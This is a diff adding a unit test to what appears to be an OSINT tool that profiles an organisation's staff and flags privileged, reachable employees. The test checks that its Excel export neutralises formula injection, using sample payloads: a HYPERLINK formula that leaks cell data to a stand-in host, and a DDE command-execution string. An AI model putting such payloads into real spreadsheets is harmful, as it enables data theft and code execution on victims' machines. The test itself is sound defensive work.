@@ -567,3 +567,20 @@ def test_high_value_finding_counts_reachable_employees_only():
                {"name": "Quiet Q", "title": "Payroll Clerk", "source_url": "u"}]          # no contact info
     f = [x for x in baseline_findings({"employees": people}) if "high-value" in x["title"]]
     assert len(f) == 1 and f[0]["title"].startswith("3 ") and "IT / privileged access: 3" in f[0]["evidence"]
+
+
+def test_excel_export_neutralises_formula_injection(tmp_path):
+    import openpyxl
+
+    from osint.export import write_report
+
+    path = write_report({"target": {"name": '=HYPERLINK("http://evil.example/?"&B5,"click")'},
+                         "employees": [{"name": "=1+1", "title": "+cmd|' /C calc'!A0",
+                                        "source_url": "https://x.edu/staff"}],
+                         "summary": {}, "email_format": {}}, tmp_path / "r.xlsx")
+    wb = openpyxl.load_workbook(path)
+    cells = [c for ws in wb for row in ws.iter_rows() for c in row]
+    assert not [c.coordinate for c in cells if c.data_type == "f"]
+    assert any(c.value == "=1+1" for c in cells)                           # text preserved verbatim
+    link = next(c for c in wb["Employees"][2] if c.value == "https://x.edu/staff")
+    assert link.hyperlink.target == "https://x.edu/staff"
